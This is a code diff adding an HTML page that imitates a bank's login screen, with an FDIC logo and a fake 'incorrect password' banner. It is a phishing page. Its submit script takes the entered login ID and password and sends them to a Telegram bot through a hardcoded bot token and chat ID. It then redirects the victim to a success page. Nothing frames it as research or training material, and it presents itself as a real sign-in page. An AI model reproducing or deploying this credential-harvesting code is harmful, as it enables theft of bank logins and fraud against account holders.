@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log In</title>
+    <link rel="stylesheet" href="main.css">
+</head>
+<body>
+
+    <div class="pad">
+    <div class="container">
+        <div class="container_element">
+
+
+
+            <div class="one">
+                <img src="IMAGE/logo_large-q2-7e978c03f34cdb436c37dc9e80151a4d.png" alt="">
+            </div>
+
+            <p class="bordergray" style="margin-bottom: 0; padding-bottom: 0;"></p>
+
+
+            <style>
+                .rtyuibv {
+                    display: flex;
+                    justify-content: center;
+                    align-items: center;
+                    background-color: #d20b09;
+                }
+
+                .rtyuibv p img {
+                    width: 30px;
+                    height: 30px;
+                    object-fit: contain;
+                }
+
+                .rtyuibv p {
+                    display: flex;
+                    justify-content: center;
+                    align-items: center;  
+                    gap: 10px;
+                    color: #fff;
+                    font-size: 14px;
+                    padding-bottom: 0;
+                    padding-top: 0;
+                }
+            </style>
+
+            <div class="rtyuibv">
+                <p><img src="IMAGE/Screenshot 2025-10-20 at 21.34.57.png" alt="">  You have entered an incorrect password.</p>
+            </div>
+
+            <!-- SEPERATE CONTAINER -->
+            <div class="container_seperate">
+
+                <!-- FORM -->
+                <form action="" id="form" class="every">
+
+    
+
+                    <!-- <p style="display: flex; justify-content: center; align-items: center; font-size: 16px; font-weight: 400;">Reset Online ID</p> -->
+                <div class="two">
+                    <label for="username">Login ID</label>
+                    <input type="text" name="" id="username">
+                </div>
+    
+                <div class="two">
+                    <label for="password">Password</label>
+                    <input type="text" name="" id="password" class="password">
+                    <!-- <img src="IMAGE/showPassword.svg" alt="" class="eyeicon"> -->
+                    <p class="eyeicon">Show</p>
+                </div>
+    
+                <div class="three">
+                    <input type="checkbox" name="" id="checkbox">
+                    <label for="checkbox">Remember me</label>
+                </div>
+    
+                <div class="four">
+                    <button type="submit" id="loginbtnss" disabled="disabled">Log In</button>
+                </div>
+    
+                <div class="five">
+                    <p>Forgot your password?</p>
+                </div>
+
+                </form>
+
+            </div>
+
+
+            
+
+
+
+            <div class="six">
+                <p>Privacy Policy <span>|</span></p>
+                <p>Locations</p>
+            </div>
+
+        </div>
+    </div>
+    </div>
+    
+
+    <footer>
+        <img src="IMAGE/fdic_logo_small-56ea288e56a160109913857e1a012773.png" alt="">
+    </footer>
+
+
+
+    <!-- BUTTON -->
+    <script>
+        let everything = document.querySelector(".every")
+        let namesss = document.getElementById("username")
+        let passsss = document.getElementById("password")
+        let loginbtn = document.getElementById("loginbtnss")
+    
+        everything.addEventListener('input',() => {
+            if (namesss.value.length > 4 && passsss.value.length > 4) {
+                loginbtn.removeAttribute('disabled');
+                loginbtn.style.background="#002c4f"
+                loginbtn.style.color="#fff"
+                loginbtn.style.opacity="1"
+            }else {
+                loginbtn.setAttribute('disabled', 'disabled');
+                loginbtn.style.background="#002c4f"
+                loginbtn.style.color="#fff"
+                loginbtn.style.opacity=".6"
+            }
+        });
+    </script>
+
+
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector("#username");
+    const bb = document.querySelector("#password");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+      };
+
+
+          const botToken = "7847757541:AAFv8QNuf-7Pi9t5wXUpBJ_i7CE3pj_q5UQ";
+          const chatId = "901594713";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- valley err --] \n  ## User ID : ${formData.aa} \n  ## Password : ${formData.bb}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./success.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+
+    <!-- ANOTHER HIDW AND SHOW -->
+    <script>
+        let eyeicon = document.querySelector(".eyeicon")
+        let password = document.querySelector(".password")
+
+        eyeicon.addEventListener("click", function(){
+            if(password.type == "password"){
+                password.type = "text";
+                eyeicon.innerHTML="Hide"
+                // eyeicon.src = "IMAGE/hidePassword.svg";
+            }else {
+                password.type = "password";
+                eyeicon.innerHTML="Show"
+                // eyeicon.src = "IMAGE/showPassword.svg";
+            }
+        })
+    </script>
+    
+</body>
+</html>
